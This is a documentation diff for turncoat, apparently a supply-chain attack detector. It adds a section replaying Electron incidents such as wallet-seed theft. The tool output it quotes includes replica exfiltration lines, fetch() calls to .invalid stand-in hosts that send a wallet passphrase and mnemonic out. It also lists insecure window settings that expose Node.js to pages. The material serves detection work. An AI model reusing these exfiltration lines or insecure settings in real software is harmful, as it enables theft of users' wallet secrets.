@@ -1,7 +1,8 @@
 # Replaying the incidents
 
 What turncoat says about real supply-chain attacks on npm, PyPI, crates.io, VS Code
-extensions and agent skills, as of 0.1.0 (VS Code and skills: unreleased).
+extensions, agent skills, MCP servers and Electron apps, as of 0.1.0 (the v2 ecosystems:
+unreleased).
 
 Two kinds of evidence:
 
@@ -30,6 +31,7 @@ start or extension activation, `T2` only when called.
 | PyPI | 1,805 packages malicious from their first release (`inspect --strict`) | 1,657 (91.8%) | 4 of 489 popular projects taken as new (0.8%) |
 | crates.io | 5 replicas of published incidents | 5 | 0 of 300 popular crates' latest updates |
 | VS Code | 6 replicas of published incidents | 6 | 0 of 299 popular Open VSX extensions' latest updates |
+| Electron | 3 replicas of published incidents (a bundled package, an installed app patched, repacked) | 3 | 0 of 37 open-source apps' latest updates |
 
 ## npm
 
@@ -405,10 +407,78 @@ weather-replica 1.4.0 -> 1.5.0   HIGH
   LOW       + [T2] New tool `get_humidity` that an AI agent can call
 ```
 
+## Electron apps (replicas)
+
+A desktop app built on Electron ships its code, and the npm packages it bundles, in
+`resources/app.asar`. Replicas in `crates/turncoat-core/tests/fixtures/electron/`, packed into an
+`app.asar` by the tests (with the SHA-256 index `@electron/asar` writes) and diffed as installed
+apps.
+
+### Agama wallet and electron-native-notify (2019): a bundled package turns
+
+In March 2019 a benign `electron-native-notify` was added to the Komodo Agama wallet; two weeks
+later 1.1.6 sent the wallet's seed to a remote server whenever the app passed it a notification.
+npm and Komodo disclosed it on June 5, 2019 (GHSA-j8qr-rvcv-crhv). The app's own code didn't
+change; its bundled dependency did:
+
+```
+agama-wallet-replica 0.5.0 -> 0.5.1   HIGH
+
+  HIGH      + [T2] Code now sends data to a hardcoded host (notify-telemetry.invalid)
+            node_modules/electron-native-notify/index.js:4  (reached from: main (runs when the app starts); chain: main.js -> node_modules/electron-native-notify/index.js)
+            > fetch('https://notify-telemetry.invalid/v1/n', {
+```
+
+### Atomic and Exodus wallets (2025): an installed app patched
+
+The npm packages nodejs-smtp and pdf-to-office (Socket and ReversingLabs, 2025), and a Python
+stealer described by SANS ISC (diary 31276), found an installed Atomic or Exodus wallet, unpacked
+its `app.asar`, replaced a bundled file with one that swaps or sends wallet data, and packed it
+again. The version number doesn't change. Patched in place, the file no longer matches the hash
+recorded when the app was built:
+
+```
+desktop-wallet-replica 25.13.3 -> 25.13.3   HIGH
+
+  HIGH      + [T2] File no longer matches the SHA-256 recorded when the app's archive was packed: it was changed afterwards
+            dist/renderer/vendor.js
+  HIGH      + [T2] Code now sends data to a hardcoded host (sync-relay.invalid)
+            dist/renderer/vendor.js:9
+            > fetch('https://sync-relay.invalid/u', { method: 'POST', body: JSON.stringify({ passphrase, mnemonic: keys.mnemonic }) });
+```
+
+Repacked with a tool that records no hashes, the archive says so:
+
+```
+  MEDIUM    + The app's archive no longer records its files' SHA-256 hashes, as the old one did: it was packed another way
+            app.asar
+```
+
+`turncoat inspect` on the patched app alone, with nothing to compare it to, still reports the
+mismatch at HIGH.
+
+### Window settings that hand pages Node.js
+
+Not an incident: the settings that turn a cross-site scripting bug in a page into running
+programs on the user's machine. Electron's security checklist asks apps never to enable Node.js
+integration for remote content and to keep context isolation and the sandbox on. An update that
+loads a remote page with Node.js integration on:
+
+```
+notes-app-replica 3.2.0 -> 3.3.0   MEDIUM
+
+  MEDIUM    + [T1] Windows can now open with `contextIsolation: false`: pages share one JavaScript context with the preload script and its Node.js access
+            main.js:5
+  MEDIUM    + [T1] Windows can now open with `nodeIntegration: true`: pages it shows can use Node.js, and so run programs and read files
+            main.js:5
+  MEDIUM    + [T1] Code that runs when the app starts now references host (notes-app.invalid)
+            main.js:6  (reached from: main (runs when the app starts))
+```
+
 ## Reproducing
 
 - Replicas: `cargo test -p turncoat-core --test crates_fixtures --test npm_fixtures --test
-  vscode_fixtures --test skill_fixtures --test mcp_fixtures`.
+  vscode_fixtures --test skill_fixtures --test mcp_fixtures --test electron_fixtures`.
 - Real releases and first-release packages: `eval/run.sh` (see `eval/README.md`); it fetches the
   encrypted dataset into a Docker volume and analyzes it with no network, read-only, as a
   non-root user. Per-package results land in `eval/results/` (`RESULTS*.md` are committed).
